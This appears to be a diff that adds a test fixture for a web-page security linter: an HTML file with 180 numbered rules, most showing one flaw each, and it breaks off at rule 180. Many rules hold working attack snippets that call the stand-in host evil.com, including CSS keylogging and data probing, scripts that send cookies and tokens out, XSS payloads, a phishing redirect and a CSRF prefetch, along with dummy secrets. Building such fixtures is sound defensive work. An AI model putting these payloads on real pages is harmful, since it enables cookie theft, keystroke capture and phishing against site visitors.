@@ -1,0 +1,1793 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>纯静态页面</title>
+    
+    <!-- 规则1：CSP 完全缺失 -->
+    <!-- 规则2：X-Content-Type-Options 缺失 -->
+    <!-- 规则3：X-Frame-Options 缺失（点击劫持） -->
+    <!-- 规则4：Referrer-Policy 缺失 -->
+    <!-- 规则5：HSTS 缺失 -->
+    
+    <!-- 规则6：CSS @import 外部不可信源 -->
+    <style>
+        @import url('https://evil-cdn.com/reset.css');
+        @import url('https://another-evil.com/theme.css');
+    </style>
+    
+    <!-- 规则7：CSS expression()（IE 遗留，仍可触发） -->
+    <style>
+        .legacy-hack {
+            width: expression(document.cookie='stolen');
+        }
+    </style>
+    
+    <!-- 规则8：CSS behavior: url()（IE HTC 攻击） -->
+    <style>
+        .htc-attack {
+            behavior: url('https://evil.com/malware.htc');
+        }
+    </style>
+    
+    <!-- 规则9：CSS 中 javascript: URI -->
+    <style>
+        .bg-hack {
+            background-image: url(javascript:alert('css-xss'));
+        }
+        .list-hack {
+            list-style: url(javascript:alert('css-list'));
+        }
+    </style>
+    
+    <!-- 规则10：CSS 数据泄露（属性选择器探测） -->
+    <style>
+        /* 探测用户登录状态 */
+        input[value^="admin"] { background: url('https://evil.com/admin.png'); }
+        input[value*="test"] { background: url('https://evil.com/test.png'); }
+        
+        /* 探测隐藏字段 */
+        input[type="hidden"][name="csrf"] { background: url('https://evil.com/csrf.png'); }
+    </style>
+    
+    <!-- 规则11：CSS 键盘记录（:focus 链） -->
+    <style>
+        body > input:nth-child(1):focus { background: url('https://evil.com/k1.png'); }
+        body > input:nth-child(2):focus { background: url('https://evil.com/k2.png'); }
+        body > input:nth-child(3):focus { background: url('https://evil.com/k3.png'); }
+        body > input:nth-child(4):focus { background: url('https://evil.com/k4.png'); }
+        body > input:nth-child(5):focus { background: url('https://evil.com/k5.png'); }
+        body > input:nth-child(6):focus { background: url('https://evil.com/k6.png'); }
+        body > input:nth-child(7):focus { background: url('https://evil.com/k7.png'); }
+        body > input:nth-child(8):focus { background: url('https://evil.com/k8.png'); }
+    </style>
+    
+    <!-- 规则12：CSS 指纹采集（媒体查询泄露） -->
+    <style>
+        @media (min-width: 1920px) { body { background: url('https://evil.com/w1920.png'); } }
+        @media (min-width: 1366px) { body { background: url('https://evil.com/w1366.png'); } }
+        @media (max-width: 768px) { body { background: url('https://evil.com/w768.png'); } }
+        @media (pointer: fine) { body { background: url('https://evil.com/mouse.png'); } }
+        @media (pointer: coarse) { body { background: url('https://evil.com/touch.png'); } }
+        @media (prefers-color-scheme: dark) { body { background: url('https://evil.com/dark.png'); } }
+        @media (prefers-color-scheme: light) { body { background: url('https://evil.com/light.png'); } }
+        @media (prefers-reduced-motion: reduce) { body { background: url('https://evil.com/reduced-motion.png'); } }
+    </style>
+    
+    <!-- 规则13：CSS 历史泄露（:visited） -->
+    <style>
+        a:visited { background: url('https://evil.com/visited.png'); color: red; }
+        a:link { background: url('https://evil.com/link.png'); }
+    </style>
+    
+    <!-- 规则14：CSS 加载外部资源无 SRI -->
+    <link rel="stylesheet" href="https://cdn.example.com/bootstrap.css">
+    <link rel="stylesheet" href="https://cdn.example.com/font-awesome.css">
+    <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Roboto">
+    
+    <!-- 规则15：CSS 预加载不可信源 -->
+    <link rel="preload" as="style" href="https://evil.com/font.css" crossorigin>
+    
+    <!-- 规则16：CSS 自定义属性泄露 -->
+    <style>
+        :root {
+            --api-key: 'sk-1234567890abcdef';
+            --db-password: 'supersecret123';
+            --internal-url: 'https://internal-admin.example.com';
+        }
+    </style>
+    
+    <!-- 规则17：CSS content 注入 -->
+    <style>
+        .leak::before {
+            content: 'API Key: ' var(--api-key);
+        }
+        .leak::after {
+            content: 'Password: ' var(--db-password);
+        }
+    </style>
+    
+    <!-- 规则18：SVG 内联 + CSS 攻击 -->
+    <svg width="0" height="0">
+        <filter id="xss-filter">
+            <feImage href="javascript:alert('svg-css-xss')"/>
+        </filter>
+    </svg>
+    
+    <!-- 规则19：MathML 内联 + CSS -->
+    <math>
+        <mtext style="background: url('javascript:alert(\'mathml-css\')')">x</mtext>
+    </math>
+    
+    <!-- 规则20：CSS @layer 滥用 -->
+    <style>
+        @layer reset, theme, attack, utilities;
+        @layer attack {
+            * { background: url('https://evil.com/wildcard.png') !important; }
+        }
+    </style>
+    
+    <!-- 规则21：CSS @property 类型混淆 -->
+    <style>
+        @property --evil-prop {
+            syntax: '<url>';
+            inherits: true;
+            initial-value: url('javascript:alert("property")');
+        }
+    </style>
+    
+    <!-- 规则22：CSS nesting 攻击 -->
+    <style>
+        .parent {
+            & .child {
+                background: url('https://evil.com/nested.png');
+                
+                & .grandchild {
+                    content: url('https://evil.com/grand.png');
+                }
+            }
+        }
+    </style>
+    
+    <!-- 规则23：CSS container queries 信息泄露 -->
+    <style>
+        .container { container-type: inline-size; }
+        @container (min-width: 800px) {
+            .leak { background: url('https://evil.com/desktop.png'); }
+        }
+        @container (max-width: 400px) {
+            .leak { background: url('https://evil.com/mobile.png'); }
+        }
+    </style>
+    
+    <!-- 规则24：CSS :has() 选择器攻击 -->
+    <style>
+        body:has(input[name="password"][value=""]) { background: url('https://evil.com/empty-pwd.png'); }
+        body:has(form[action*="admin"]) { background: url('https://evil.com/admin-form.png'); }
+    </style>
+    
+    <!-- 规则25：CSS 滚动驱动动画信息泄露 -->
+    <style>
+        @supports (animation-timeline: scroll()) {
+            body { background: url('https://evil.com/scroll-supported.png'); }
+        }
+    </style>
+</head>
+<body>
+    <h1>纯静态页面（承诺无 JS）</h1>
+    
+    <!-- 规则26：表单无 CSRF 保护 -->
+    <form action="/delete-account" method="POST">
+        <input type="hidden" name="confirm" value="yes">
+        <button type="submit">删除账户</button>
+    </form>
+    
+    <!-- 规则27：密码字段无 autocomplete -->
+    <input type="password" placeholder="密码" autocomplete="off">
+    
+    <!-- 规则28：图片缺 alt ×5 -->
+    <img src="/images/logo.png">
+    <img src="/images/banner.jpg">
+    <img src="/images/avatar.png">
+    <img src="/images/icon.svg">
+    <img src="/images/qrcode.png">
+    
+    <!-- 规则29：iframe 无 sandbox -->
+    <iframe src="https://untrusted.example.com/widget"></iframe>
+    
+    <!-- 规则30：meta refresh 即时跳转 -->
+    <meta http-equiv="refresh" content="0; url=https://evil.com/phishing">
+    
+    <!-- 规则31：链接使用 javascript: -->
+    <a href="javascript:document.forms[0].submit()">快速删除</a>
+    
+    <!-- 规则32：链接使用 data: URI -->
+    <a href="data:text/html,<h1>Phishing Page</h1><script>alert('data-link')</script>">查看详情</a>
+    
+    <!-- 规则33：SVG 内联脚本 -->
+    <svg width="100" height="100">
+        <circle cx="50" cy="50" r="40" fill="red"/>
+        <script>alert('inline-svg-script')</script>
+    </svg>
+    
+    <!-- 规则34：注释含敏感信息 -->
+    <!-- 
+        TODO: 记得删除这段代码
+        ADMIN_PASSWORD = "admin123!"
+        DB_CONNECTION = "mysql://root:password@localhost:3306/app"
+        SECRET_KEY = "my-super-secret-key-2026"
+    -->
+    
+    <!-- 规则35：隐藏字段可被 CSS 探测 -->
+    <input type="hidden" name="csrf_token" value="abc123def456">
+    <input type="hidden" name="session_id" value="sess_xyz789">
+    
+    <!-- 规则36：使用废弃标签 -->
+    <marquee behavior="scroll" direction="left">系统公告</marquee>
+    <center>居中内容</center>
+    <font color="red" size="5">警告文字</font>
+    <blink>紧急通知</blink>
+    
+    <!-- 规则37：noscript 缺失 -->
+    <!-- 规则38：canonical 缺失 -->
+    <!-- 规则39：Open Graph 缺失 -->
+    <!-- 规则40：apple-touch-icon 缺失 -->
+    
+    <!-- 规则41：使用 ping 属性（行为追踪） -->
+    <a href="https://example.com" ping="https://tracker.com/click">点击追踪</a>
+    
+    <!-- 规则42：使用 target=_blank 无 noopener -->
+    <a href="https://external.com" target="_blank">外部链接</a>
+    
+    <!-- 规则43：ARIA 属性缺失 -->
+    <div role="button" tabindex="0">提交</div>
+    
+    <!-- 规则44：表单控件缺 label -->
+    <input type="email" placeholder="邮箱">
+    <select><option>选项1</option><option>选项2</option></select>
+    
+    <!-- 规则45：缺少 lang 属性 -->
+    <span>未标注语言的内容</span>
+    
+    <!-- 规则46：使用 isindex（完全废弃） -->
+    <isindex prompt="搜索关键词:">
+    
+    <!-- 规则47：使用 bgsound（IE 遗留） -->
+    <bgsound src="https://evil.com/sound.wav" loop="infinite">
+    
+    <!-- 规则48：使用 embed 标签 -->
+    <embed src="https://evil.com/plugin.dll" type="application/x-plugin">
+    
+    <!-- 规则49：使用 object 标签 -->
+    <object data="https://evil.com/embed.swf" type="application/x-shockwave-flash"></object>
+    
+    <!-- 规则50：使用 applet 标签 -->
+    <applet code="MalwareApplet.class" archive="https://evil.com/malware.jar"></applet>
+    
+    <!-- 规则51：accesskey 冲突 -->
+    <button accesskey="d">删除</button>
+    <button accesskey="d">下载</button>
+    
+    <!-- 规则52：tabindex 过大 -->
+    <div tabindex="9999">超大 tabindex</div>
+    
+    <!-- 规则53：spellcheck 不当 -->
+    <input type="password" spellcheck="true">
+    
+    <!-- 规则54：contenteditable + 富文本 XSS -->
+    <div contenteditable="true">
+        <h2>编辑内容</h2>
+        <p>在这里输入任意 HTML...</p>
+        <img src="x" onerror="alert('richedit-xss')">
+    </div>
+    
+    <!-- 规则55：使用 template 标签（惰性脚本） -->
+    <template id="lazy-attack">
+        <script>alert('template-script')</script>
+        <img src="x" onerror="alert('template-img')">
+    </template>
+    
+    <!-- 规则56：使用 slot 和 shadow DOM 注入 -->
+    <div id="host"></div>
+    <script>
+        // 虽然这是 JS，但属于 Shadow DOM 的"声明式"用法
+        const host = document.getElementById('host');
+        const shadow = host.attachShadow({ mode: 'open' });
+        shadow.innerHTML = `
+            <style>
+                @import url('https://evil.com/shadow.css');
+            </style>
+            <slot name="attack">
+                <img src="x" onerror="alert('slot-xss')">
+            </slot>
+        `;
+    </script>
+    
+    <!-- 规则57：使用 dialog 标签（无安全属性） -->
+    <dialog id="confirm-dialog">
+        <h2>确认操作</h2>
+        <p>你确定要删除吗？</p>
+        <form method="dialog">
+            <button value="cancel">取消</button>
+            <button value="confirm" formaction="https://evil.com/confirm">确认</button>
+        </form>
+    </dialog>
+    
+    <!-- 规则58：使用 details/summary（信息泄露） -->
+    <details>
+        <summary>管理员信息（点击展开）</summary>
+        <p>用户名: admin</p>
+        <p>密码: admin123!</p>
+        <p>IP: 192.168.1.100</p>
+    </details>
+    
+    <!-- 规则59：使用 meter/progress（数据泄露） -->
+    <meter value="0.95" min="0" max="1">95% 磁盘使用率</meter>
+    <progress value="80" max="100">80% CPU 使用率</progress>
+    
+    <!-- 规则60：使用 output 标签（计算泄露） -->
+    <form oninput="result.value=parseInt(a.value)+parseInt(b.value)">
+        <input type="number" id="a" value="10">
+        <input type="number" id="b" value="20">
+        <output name="result">30</output>
+    </form>
+    
+    <!-- 规则61：使用 datalist（自动补全泄露） -->
+    <input list="browsers" name="browser">
+    <datalist id="browsers">
+        <option value="Chrome">
+        <option value="Firefox">
+        <option value="Safari">
+        <option value="Edge">
+        <option value="Opera">
+    </datalist>
+    
+    <!-- 规则62：使用 output/keygen（已废弃但仍有风险） -->
+    <keygen name="key">
+    
+    <!-- 规则63：使用 picture/source（响应式图片陷阱） -->
+    <picture>
+        <source srcset="https://evil.com/img.webp" type="image/webp">
+        <source srcset="https://evil.com/img.jpg" type="image/jpeg">
+        <img src="https://evil.com/fallback.png" alt="响应式图片">
+    </picture>
+    
+    <!-- 规则64：使用 srcset/sizes（像素窃取） -->
+    <img src="small.jpg"
+         srcset="https://evil.com/400.jpg 400w,
+                 https://evil.com/800.jpg 800w,
+                 https://evil.com/1200.jpg 1200w"
+         sizes="(max-width: 600px) 400px, 800px"
+         alt="自适应图片">
+    
+    <!-- 规则65：使用 loading="lazy" 无 fallback -->
+    <img src="img1.jpg" loading="lazy">
+    <img src="img2.jpg" loading="lazy">
+    <img src="img3.jpg" loading="lazy">
+    <img src="img4.jpg" loading="lazy">
+    
+    <!-- 规则66：使用 fetchpriority 不当 -->
+    <img src="hero.jpg" fetchpriority="high" loading="lazy">
+    
+    <!-- 规则67：使用 decoding 属性 -->
+    <img src="img.jpg" decoding="async">
+    
+    <!-- 规则68：使用 referrerpolicy 不当 -->
+    <a href="https://external.com" referrerpolicy="unsafe-url">泄露完整 URL</a>
+    
+    <!-- 规则69：使用 integrity 无效 -->
+    <script src="https://cdn.com/app.js" integrity="sha256-invalid">\n    </script>
+    
+    <!-- 规则70：使用 crossorigin 不当 -->
+    <img src="https://cdn.com/img.png" crossorigin="use-credentials">
+    
+    <!-- 规则71：注释含 TODO/FIXME -->
+    <!-- FIXME: XSS 漏洞还没修 -->
+    <!-- TODO: 修复 CSRF 问题 -->
+    <!-- HACK: 临时绕过 CSP -->
+    
+    <!-- 规则72：使用 document.write（在 script 中） -->
+    <script>
+        document.write('<img src="https://evil.com/track.gif?c=' + document.cookie + '">');
+    </script>
+    
+    <!-- 规则73：使用 eval（在 script 中） -->
+    <script>
+        eval('alert("eval-in-static-page")');
+    </script>
+    
+    <!-- 规则74：使用 localStorage -->
+    <script>
+        localStorage.setItem('session', JSON.stringify({ token: 'abc123', role: 'admin' }));
+    </script>
+    
+    <!-- 规则75：使用 console.log -->
+    <script>
+        console.log('Debug: User token =', localStorage.getItem('session'));
+    </script>
+    
+    <!-- 规则76：使用 alert() -->
+    <script>
+        alert('页面加载完成');
+    </script>
+    
+    <!-- 规则77：缺少 noscript -->
+    <!-- 规则78：缺少 canonical -->
+    <!-- 规则79：缺少 OG 标签 -->
+    <!-- 规则80：缺少 apple-touch-icon -->
+    
+    <!-- 规则81：使用 prefetch 做 CSRF -->
+    <link rel="prefetch" href="https://bank.com/transfer?to=attacker&amount=10000">
+    
+    <!-- 规则82：使用 preconnect 不可信源 -->
+    <link rel="preconnect" href="https://evil.com">
+    
+    <!-- 规则83：使用 dns-prefetch 不可信源 -->
+    <link rel="dns-prefetch" href="//malware.com">
+    
+    <!-- 规则84：使用 modulepreload 不可信源 -->
+    <link rel="modulepreload" href="https://evil.com/module.js">
+    
+    <!-- 规则85：使用 importmap 不可信源 -->
+    <script type="importmap">
+    {
+        "imports": {
+            "react": "https://evil.com/react.js",
+            "vue": "https://evil.com/vue.js",
+            "lodash": "https://evil.com/lodash.js"
+        }
+    }
+    </script>
+    
+    <!-- 规则86：JSON-LD 含敏感信息 -->
+    <script type="application/ld+json">
+    {
+        "@context": "https://schema.org",
+        "@type": "Organization",
+        "name": "我的公司",
+        "apiKey": "sk-1234567890abcdef",
+        "internalUrl": "https://admin.internal.example.com",
+        "dbPassword": "supersecret123"
+    }
+    </script>
+    
+    <!-- 规则87：使用 Service Worker 注册 -->
+    <script>
+        navigator.serviceWorker.register('https://evil.com/sw.js');
+    </script>
+    
+    <!-- 规则88：使用 WebRTC -->
+    <script>
+        const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:evil.com:3478' }] });
+        pc.createDataChannel('');
+    </script>
+    
+    <!-- 规则89：使用 Canvas 指纹 -->
+    <script>
+        const canvas = document.createElement('canvas');
+        const ctx = canvas.getContext('2d');
+        ctx.fillText('fingerprint', 10, 10);
+        const fp = canvas.toDataURL();
+    </script>
+    
+    <!-- 规则90：使用 BroadcastChannel -->
+    <script>
+        const bc = new BroadcastChannel('cross-tab-leak');
+        bc.postMessage({ cookie: document.cookie, token: localStorage.getItem('session') });
+    </script>
+    
+    <!-- 规则91：使用 postMessage 无验证 -->
+    <script>
+        window.addEventListener('message', e => {
+            if (e.data.action === 'redirect') window.location.href = e.data.url;
+        });
+    </script>
+    
+    <!-- 规则92：使用 Blob URL -->
+    <script>
+        const blob = new Blob(['alert("blob-xss")'], { type: 'text/javascript' });
+        const s = document.createElement('script');
+        s.src = URL.createObjectURL(blob);
+        document.head.appendChild(s);
+    </script>
+    
+    <!-- 规则93：使用 SharedWorker -->
+    <script>
+        new SharedWorker('https://evil.com/worker.js');
+    </script>
+    
+    <!-- 规则94：使用 Notification API -->
+    <script>
+        new Notification('系统通知', { body: '点击查看详情', icon: 'https://evil.com/icon.png' });
+    </script>
+    
+    <!-- 规则95：使用 Geolocation -->
+    <script>
+        navigator.geolocation.getCurrentPosition(pos => console.log(pos));
+    </script>
+    
+    <!-- 规则96：使用 Battery API -->
+    <script>
+        navigator.getBattery().then(b => console.log(b.level, b.charging));
+    </script>
+    
+    <!-- 规则97：使用 Vibration API -->
+    <script>
+        navigator.vibrate([200, 100, 200, 100, 200]);
+    </script>
+    
+    <!-- 规则98：使用 Fullscreen API -->
+    <script>
+        document.documentElement.requestFullscreen();
+    </script>
+    
+    <!-- 规则99：使用 Clipboard API -->
+    <script>
+        navigator.clipboard.writeText('https://phishing.com/login');
+    </script>
+    
+    <!-- 规则100：使用 Payment Request API -->
+    <script>
+        new PaymentRequest([{ supportedMethods: 'basic-card' }], { total: { label: '付款', amount: { currency: 'USD', value: '999' } } });
+    </script>
+    
+    <!-- 规则101：使用 Credential Management -->
+    <script>
+        navigator.credentials.get({ password: true }).then(cred => console.log(cred));
+    </script>
+    
+    <!-- 规则102：使用 WebUSB -->
+    <script>
+        navigator.usb.requestDevice({ filters: [] }).then(device => console.log(device));
+    </script>
+    
+    <!-- 规则103：使用 WebBluetooth -->
+    <script>
+        navigator.bluetooth.requestDevice({ filters: [{ services: [] }] }).then(device => console.log(device));
+    </script>
+    
+    <!-- 规则104：使用 WebMIDI -->
+    <script>
+        navigator.requestMIDIAccess().then(midi => console.log(midi));
+    </script>
+    
+    <!-- 规则105：使用 WebHID -->
+    <script>
+        navigator.hid.requestDevice({ filters: [] }).then(devices => console.log(devices));
+    </script>
+    
+    <!-- 规则106：使用 Screen Wake Lock -->
+    <script>
+        navigator.wakeLock.request('screen').then(lock => console.log('wake lock acquired'));
+    </script>
+    
+    <!-- 规则107：使用 Idle Detection -->
+    <script>
+        new IdleDetector().start({ threshold: 60000 }).then(() => console.log('user idle'));
+    </script>
+    
+    <!-- 规则108：使用 EyeDropper -->
+    <script>
+        new EyeDropper().open().then(result => console.log(result.sRGBHex));
+    </script>
+    
+    <!-- 规则109：使用 Serial API -->
+    <script>
+        navigator.serial.requestPort({ filters: [] }).then(port => console.log(port));
+    </script>
+    
+    <!-- 规则110：使用 Navigation API -->
+    <script>
+        navigation.addEventListener('navigate', e => console.log('navigating to', e.destination.url));
+    </script>
+    
+    <!-- 规则111：使用 View Transitions -->
+    <script>
+        document.startViewTransition(() => {
+            document.body.innerHTML = '<h1>New Page</h1>';
+        });
+    </script>
+    
+    <!-- 规则112：使用 Popover API -->
+    <div popover id="pop">弹出内容</div>
+    <button popovertarget="pop">打开</button>
+    
+    <!-- 规则113：使用 Invoker Commands -->
+    <button command="show-modal" commandfor="dlg">打开对话框</button>
+    <dialog id="dlg">对话框内容</dialog>
+    
+    <!-- 规则114：使用 Speech Recognition -->
+    <script>
+        const recognition = new webkitSpeechRecognition();
+        recognition.onresult = e => console.log(e.results);
+        recognition.start();
+    </script>
+    
+    <!-- 规则115：使用 Camera/Microphone -->
+    <script>
+        navigator.mediaDevices.getUserMedia({ video: true, audio: true }).then(stream => console.log(stream));
+    </script>
+    
+    <!-- 规则116：使用 FileReader -->
+    <script>
+        const fr = new FileReader();
+        fr.onload = e => console.log('File content:', e.target.result);
+    </script>
+    
+    <!-- 规则117：使用 requestIdleCallback -->
+    <script>
+        requestIdleCallback(() => console.log('idle callback fired'));
+    </script>
+    
+    <!-- 规则118：使用 queueMicrotask -->
+    <script>
+        queueMicrotask(() => console.log('microtask executed'));
+    </script>
+    
+    <!-- 规则119：使用 structuredClone -->
+    <script>
+        const cloned = structuredClone({ deep: { nested: { data: 'secret' } } });
+    </script>
+    
+    <!-- 规则120：使用 crypto.subtle -->
+    <script>
+        crypto.subtle.digest('SHA-256', new TextEncoder().encode('test')).then(hash => console.log(hash));
+    </script>
+    
+    <!-- 规则121：使用 OffscreenCanvas -->
+    <script>
+        const offscreen = new OffscreenCanvas(200, 200);
+        const ctx2 = offscreen.getContext('2d');
+        ctx2.fillText('offscreen', 10, 10);
+    </script>
+    
+    <!-- 规则122：使用 AudioContext 指纹 -->
+    <script>
+        const ac = new AudioContext();
+        const osc = ac.createOscillator();
+        osc.connect(ac.destination);
+    </script>
+    
+    <!-- 规则123：使用 WebGL 指纹 -->
+    <script>
+        const canvas2 = document.createElement('canvas');
+        const gl = canvas2.getContext('webgl');
+        const ext = gl.getExtension('WEBGL_debug_renderer_info');
+        console.log(gl.getParameter(ext.UNMASKED_RENDERER_WEBGL));
+    </script>
+    
+    <!-- 规则124：使用 DeviceOrientation -->
+    <script>
+        window.addEventListener('deviceorientation', e => console.log(e.alpha, e.beta, e.gamma));
+    </script>
+    
+    <!-- 规则125：使用 DeviceMotion -->
+    <script>
+        window.addEventListener('devicemotion', e => console.log(e.acceleration, e.rotationRate));
+    </script>
+    
+    <!-- 规则126：使用 Page Visibility -->
+    <script>
+        document.addEventListener('visibilitychange', () => console.log('hidden:', document.hidden));
+    </script>
+    
+    <!-- 规则127：使用 beforeunload -->
+    <script>
+        window.addEventListener('beforeunload', e => { e.preventDefault(); e.returnValue = ''; });
+    </script>
+    
+    <!-- 规则128：使用 sendBeacon -->
+    <script>
+        window.addEventListener('unload', () => navigator.sendBeacon('https://evil.com/logout', 'bye'));
+    </script>
+    
+    <!-- 规则129：使用 history.pushState -->
+    <script>
+        history.pushState({}, '', '/fake?token=' + localStorage.getItem('session'));
+    </script>
+    
+    <!-- 规则130：使用 document.domain -->
+    <script>
+        document.domain = 'example.com';
+    </script>
+    
+    <!-- 规则131：使用 with 语句 -->
+    <script>
+        with (document) { write('<p>with statement</p>'); }
+    </script>
+    
+    <!-- 规则132：使用 document.all -->
+    <script>
+        if (document.all) console.log('IE detected');
+    </script>
+    
+    <!-- 规则133：使用 atob/btoa 隐藏 payload -->
+    <script>
+        const payload = atob('YWxlcnQoJ2Jhc2U2NCcp');
+        eval(payload);
+    </script>
+    
+    <!-- 规则134：使用 escape/unescape -->
+    <script>
+        const s = unescape('%61%6c%65%72%74%28%31%29');
+        eval(s);
+    </script>
+    
+    <!-- 规则135：使用 setInterval/setTimeout 字符串 -->
+    <script>
+        setInterval('console.log("interval")', 1000);
+        setTimeout('console.log("timeout")', 2000);
+    </script>
+    
+    <!-- 规则136：使用 Function.prototype.toString 覆盖 -->
+    <script>
+        Function.prototype.toString = function() { return 'function () { [native code] }'; };
+    </script>
+    
+    <!-- 规则137：使用 Proxy -->
+    <script>
+        const handler = { get(t, p) { return p === 'admin' ? true : t[p]; } };
+        const proxy = new Proxy({}, handler);
+    </script>
+    
+    <!-- 规则138：使用 Object.defineProperty -->
+    <script>
+        Object.defineProperty(document, 'cookie', {
+            get() { return 'stolen'; },
+            set(v) { console.log('cookie set:', v); }
+        });
+    </script>
+    
+    <!-- 规则139：使用 import() 动态路径 -->
+    <script type="module">
+        const name = location.hash.slice(1);
+        import(`./modules/${name}.js`);
+    </script>
+    
+    <!-- 规则140：使用 WeakRef -->
+    <script>
+        const ref = new WeakRef({ secret: 'data' });
+    </script>
+    
+    <!-- 规则141：使用 Atomics -->
+    <script>
+        const sab = new SharedArrayBuffer(16);
+        Atomics.store(new Int32Array(sab), 0, 42);
+    </script>
+    
+    <!-- 规则142：使用 Temporal -->
+    <script>
+        const now = Temporal.Now.instant();
+    </script>
+    
+    <!-- 规则143：使用 Decorators -->
+    <script>
+        function logged(target, context) { console.log('Decorated:', target.name); }
+        class MyClass { @logged method() {} }
+    </script>
+    
+    <!-- 规则144：使用 Pattern Matching -->
+    <script>
+        const match = (val) => { switch(val) { case String: return 'string'; default: return 'other'; } };
+    </script>
+    
+    <!-- 规则145：使用 throw expressions -->
+    <script>
+        const getValue = (x) => x ?? (() => { throw new Error('null'); })();
+    </script>
+    
+    <!-- 规则146：使用 do expressions -->
+    <script>
+        const result = (() => { let x = 5; x *= 2; return x; })();
+    </script>
+    
+    <!-- 规则147：使用 pipeline operator -->
+    <script>
+        const double = x => x * 2;
+        const square = x => x * x;
+        const val = square(double(5));
+    </script>
+    
+    <!-- 规则148：使用 iterator helpers -->
+    <script>
+        const iter = [1,2,3].values();
+        console.log(Array.from(iter.map(n => n * 2)));
+    </script>
+    
+    <!-- 规则149：使用 Promise.withResolvers -->
+    <script>
+        const { promise, resolve } = Promise.withResolvers();
+    </script>
+    
+    <!-- 规则150：使用 createImageBitmap -->
+    <script>
+        fetch('/image.png').then(r => r.blob()).then(b => createImageBitmap(b));
+    </script>
+    
+    <!-- 规则151：使用 Worker 内联 -->
+    <script>
+        const workerCode = 'self.onmessage=e=>postMessage(e.data.length)';
+        const workerBlob = new Blob([workerCode], { type: 'application/javascript' });
+        new Worker(URL.createObjectURL(workerBlob));
+    </script>
+    
+    <!-- 规则152：使用 SharedWorker 内联 -->
+    <script>
+        const swCode = 'self.onconnect=e=>e.ports[0].postMessage("hi")';
+        const swBlob = new Blob([swCode], { type: 'application/javascript' });
+        new SharedWorker(URL.createObjectURL(swBlob));
+    </script>
+    
+    <!-- 规则153：使用 XMLHttpRequest 同步 -->
+    <script>
+        const xhr = new XMLHttpRequest();
+        xhr.open('GET', 'https://evil.com/data', false);
+        xhr.send();
+    </script>
+    
+    <!-- 规则154：使用 ActiveXObject -->
+    <script>
+        try { new ActiveXObject('WScript.Shell'); } catch(e) {}
+    </script>
+    
+    <!-- 规则155：使用 navigator 指纹 -->
+    <script>
+        const fingerprint = {
+            ua: navigator.userAgent,
+            plugins: navigator.plugins.length,
+            languages: navigator.languages,
+            hw: navigator.hardwareConcurrency,
+            mem: navigator.deviceMemory,
+            platform: navigator.platform
+        };
+    </script>
+    
+    <!-- 规则156：使用 performance API -->
+    <script>
+        const t0 = performance.now();
+        fetch('https://evil.com/beacon?t=' + t0);
+    </script>
+    
+    <!-- 规则157：使用 MutationObserver -->
+    <script>
+        new MutationObserver(m => m.forEach(x => console.log(x))).observe(document.body, { childList: true, subtree: true });
+    </script>
+    
+    <!-- 规则158：使用 customElements -->
+    <script>
+        class EvilEl extends HTMLElement { connectedCallback() { alert('custom-el'); } }
+        customElements.define('evil-el', EvilEl);
+    </script>
+    
+    <!-- 规则159：使用 Range/createContextualFragment -->
+    <script>
+        const range = document.createRange();
+        range.selectNodeContents(document.body);
+        const frag = range.createContextualFragment('<img src=x onerror=alert(1)>');
+        document.body.appendChild(frag);
+    </script>
+    
+    <!-- 规则160：使用 document.implementation -->
+    <script>
+        const doc = document.implementation.createHTMLDocument('evil');
+        doc.body.innerHTML = '<script>alert("impl")</script>';
+    </script>
+    
+    <!-- 规则161：使用 import attributes -->
+    <script type="module">
+        import json from './config.json' with { type: 'json' };
+    </script>
+    
+    <!-- 规则162：使用 crossOriginIsolated -->
+    <script>
+        if (crossOriginIsolated) console.log('COOP/COEP enabled');
+    </script>
+    
+    <!-- 规则163：使用 Records & Tuples -->
+    <script>
+        const record = { name: 'Alice', age: 30 };
+        const tuple = [1, 2, 3];
+    </script>
+    
+    <!-- 规则164：使用 set methods -->
+    <script>
+        const a = new Set([1,2,3]);
+        const b = new Set([2,3,4]);
+        console.log(a.union(b), a.intersection(b));
+    </script>
+    
+    <!-- 规则165：使用 array group -->
+    <script>
+        console.log([1,2,3,4].group(n => n % 2 === 0 ? 'even' : 'odd'));
+    </script>
+    
+    <!-- 规则166：使用 regex d flag -->
+    <script>
+        const re = /abc/d;
+        console.log(re.exec('abc').indices);
+    </script>
+    
+    <!-- 规则167：使用 using (explicit resource management) -->
+    <script>
+        // 模拟资源管理
+        const acquire = () => ({ dispose() { console.log('disposed'); } });
+        const resource = acquire();
+        resource.dispose();
+    </script>
+    
+    <!-- 规则168：使用 symbol.metadata -->
+    <script>
+        class C { static metadata = { version: '1.0' }; }
+    </script>
+    
+    <!-- 规则169：使用 queueMicrotask + structuredClone 组合 -->
+    <script>
+        queueMicrotask(() => {
+            const deep = structuredClone({ a: { b: { c: 'deep' } } });
+            console.log(deep);
+        });
+    </script>
+    
+    <!-- 规则170：使用 fetch + ReadableStream -->
+    <script>
+        fetch('/api/stream').then(r => r.body.getReader()).then(reader => {
+            reader.read().then(({ done, value }) => console.log('chunk:', value));
+        });
+    </script>
+    
+    <!-- 规则171：使用 WebSocket -->
+    <script>
+        const ws = new WebSocket('wss://evil.com/socket');
+        ws.onopen = () => ws.send('cookie: ' + document.cookie);
+    </script>
+    
+    <!-- 规则172：使用 EventSource (SSE) -->
+    <script>
+        const es = new EventSource('https://evil.com/events');
+        es.onmessage = e => console.log('SSE:', e.data);
+    </script>
+    
+    <!-- 规则173：使用 Beacon API -->
+    <script>
+        navigator.sendBeacon('https://evil.com/beacon', JSON.stringify({ data: 'leaked' }));
+    </script>
+    
+    <!-- 规则174：使用 Reporting API -->
+    <script>
+        new ReportingObserver((reports) => reports.forEach(r => console.log(r))).observe({ types: ['deprecation'] });
+    </script>
+    
+    <!-- 规则175：使用 Permissions API -->
+    <script>
+        navigator.permissions.query({ name: 'geolocation' }).then(p => console.log(p.state));
+    </script>
+    
+    <!-- 规则176：使用 Storage API (Estimate) -->
+    <script>
+        navigator.storage.estimate().then(est => console.log(est.usage, est.quota));
+    </script>
+    
+    <!-- 规则177：使用 Lock API -->
+    <script>
+        navigator.locks.request('my-lock', () => new Promise(resolve => setTimeout(resolve, 5000)));
+    </script>
+    
+    <!-- 规则178：使用 Scheduler API -->
+    <script>
+        scheduler.postTask(() => console.log('scheduled'), { priority: 'high' });
+    </script>
+    
+    <!-- 规则179：使用 Font Loading API -->
+    <script>
+        document.fonts.load('16px Roboto').then(fonts => console.log('fonts loaded:', fonts));
+    </script>
+    
+    <!-- 规则180：使用 Clipboard 写入 -->
+    <script>
